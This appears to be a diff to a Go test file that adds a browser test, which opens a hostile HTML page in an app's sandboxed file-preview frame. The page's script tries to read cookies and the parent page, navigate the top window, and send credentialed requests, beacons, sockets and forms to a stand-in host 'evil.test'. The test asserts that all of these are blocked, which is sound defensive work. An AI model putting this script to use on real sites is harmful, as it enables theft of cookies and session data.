@@ -7,11 +7,14 @@ import (
 	"fmt"
 	"io"
 	"mime/multipart"
+	"net"
 	"net/http"
 	"net/http/httptest"
 	"os"
+	"os/exec"
 	"slices"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -581,9 +584,6 @@ func TestFilePage(t *testing.T) {
 	cfg, _ := filesConfig(t)
 	h := newTestHandler(cfg)
 	path := "/lever/file/" + roomCW1 + "/" + testMessage + "/0"
-	if h.(*gate).chat.filePage.body == nil {
-		h.(*gate).chat.filePage = newChatFile("text/html; charset=utf-8", []byte("<!doctype html>"))
-	}
 	rw := chatDo(h, "c@x", "GET", path, "Sec-Fetch-Site", "same-origin", "Sec-Fetch-Mode", "navigate", "Sec-Fetch-Dest", "document")
 	csp := rw.Header().Get("Content-Security-Policy")
 	if rw.Code != http.StatusOK || rw.Header().Get("X-Frame-Options") != "DENY" || rw.Header().Get("X-Content-Type-Options") != "nosniff" {
@@ -678,4 +678,104 @@ func (d *deadlineBody) Read(p []byte) (int, error) {
 		return n, os.ErrDeadlineExceeded
 	}
 	return n, err
+}
+
+// hostilePage is an HTML file whose script tries every way out of its frame
+// it knows, one after the other, and tells the page around it what it got.
+// EVIL is another site, LEVER this one.
+const hostilePage = `<!doctype html><title>x</title><h1>Report</h1><script>
+(async () => {
+  const got = {};
+  const attempt = async (name, f) => {
+    try { got[name] = String(await f()).slice(0, 200); } catch (e) { got[name] = 'refused'; }
+  };
+  const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+  await attempt('origin', () => self.origin);
+  await attempt('cookie', () => document.cookie);
+  await attempt('storage', () => localStorage.length);
+  await attempt('parent', () => parent.document.title);
+  await attempt('top', () => { top.location.href = 'EVIL/top'; return 'set'; });
+  await attempt('popup', () => window.open('EVIL/popup') === null ? 'refused' : 'opened');
+  for (const [name, base] of [['evil', 'EVIL'], ['lever', 'LEVER/lever/api/agents?from=frame']]) {
+    await attempt(name + ' fetch', async () => (await fetch(base + '/fetch', { credentials: 'include' })).status);
+    await attempt(name + ' fetch no-cors', async () => (await fetch(base + '/nocors', { mode: 'no-cors', credentials: 'include' })).type);
+    await attempt(name + ' beacon', () => { navigator.sendBeacon(base + '/beacon', 'x'); return 'sent'; });
+    await attempt(name + ' socket', () => { new WebSocket(base.replace('https', 'wss') + '/ws'); return 'made'; });
+    await attempt(name + ' worker', () => { new Worker(base + '/worker'); return 'made'; });
+    document.body.insertAdjacentHTML('beforeend', '<img src="' + base + '/img"><link rel=stylesheet href="' + base + '/css"><iframe src="' + base + '/frame"></iframe>'
+      + '<object data="' + base + '/object"></object><video src="' + base + '/video"></video><form method=post action="' + base + '/form"><input name=a></form>');
+    await attempt(name + ' form', () => { [...document.forms].at(-1).submit(); return 'sent'; });
+    const s = document.createElement('script');
+    s.src = base + '/script';
+    document.body.append(s);
+  }
+  await wait(500);
+  parent.postMessage(got, '*');
+  await wait(200);
+  location.href = 'LEVER/lever/api/agents?from=frame/nav';
+  await wait(300);
+  location.href = 'EVIL/nav';
+})();
+</script>`
+
+// TestFilePageIsLockedInChromium opens a hostile page as a person would, in
+// lever's own page of the file, on lever's real routes and policies: no
+// request of it reaches lever or another site, and it reads nothing.
+func TestFilePageIsLockedInChromium(t *testing.T) {
+	node, chrome, nodePath := playwright(t)
+	leverLn, evilLn := listenLocal(t), listenLocal(t)
+	lever := leverLn.Addr().String()
+	_, evilPort, _ := net.SplitHostPort(evilLn.Addr().String())
+	evil := "https://evil.test:" + evilPort
+
+	var mu sync.Mutex
+	var atEvil, atLever []string
+	seen := func(list *[]string, r *http.Request) {
+		mu.Lock()
+		defer mu.Unlock()
+		*list = append(*list, r.Method+" "+r.URL.String()+" "+r.Header.Get("Sec-Fetch-Dest"))
+	}
+	serveTLSAs(t, evilLn, http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.URL.Path != "/favicon.ico" { // the browser's own, for the page of the control
+			seen(&atEvil, r)
+		}
+		w.Header().Set("Access-Control-Allow-Origin", "*")
+	}))
+	cfg, fc := filesConfig(t)
+	cfg.ServeHost = lever
+	fc.ff.data = strings.NewReplacer("EVIL", evil, "LEVER", "https://"+lever).Replace(hostilePage)
+	file := ChatFile{Name: "report.html", Size: int64(len(fc.ff.data)), Kind: chatfiles.KindPage, Preview: true}
+	fc.ff.files = []ChatFile{file}
+	fc.pages[chatOp+" "+roomOpW1] = ChatPage{Messages: []ChatMessage{{ID: testMessage, Seq: 1, Kind: "msg", FromKind: "agent", From: "w1",
+		Time: time.Now().UTC(), Files: []ChatFile{file}}}}
+	h := newTestHandler(cfg)
+	serveTLSAs(t, leverLn, http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if strings.Contains(r.URL.String(), "from=frame") {
+			seen(&atLever, r)
+		}
+		h.ServeHTTP(w, r)
+	}))
+
+	ctx, cancel := context.WithTimeout(context.Background(), 90*time.Second)
+	defer cancel()
+	path := roomOpW1 + "/" + testMessage + "/0"
+	cmd := exec.CommandContext(ctx, node, "fileframe.browser.mjs", "https://"+lever, chrome, "/lever/file/"+path+"#1", "/lever/view/"+path, evil)
+	cmd.Dir = "chatui"
+	cmd.Env = append(os.Environ(), "NODE_PATH="+nodePath, "NODE_NO_WARNINGS=1")
+	cmd.WaitDelay = 5 * time.Second
+	out, err := cmd.CombinedOutput()
+	if err != nil {
+		t.Fatalf("fileframe.browser.mjs: %v\n%s", err, out)
+	}
+	t.Logf("%s", out)
+	mu.Lock()
+	defer mu.Unlock()
+	// The browser script asks the other site for one page itself, last: the
+	// listener works.
+	if len(atEvil) != 1 || !strings.HasPrefix(atEvil[0], "GET /control ") {
+		t.Errorf("the other site was asked %q", atEvil)
+	}
+	if len(atLever) != 0 {
+		t.Errorf("the frame asked lever %q", atLever)
+	}
 }
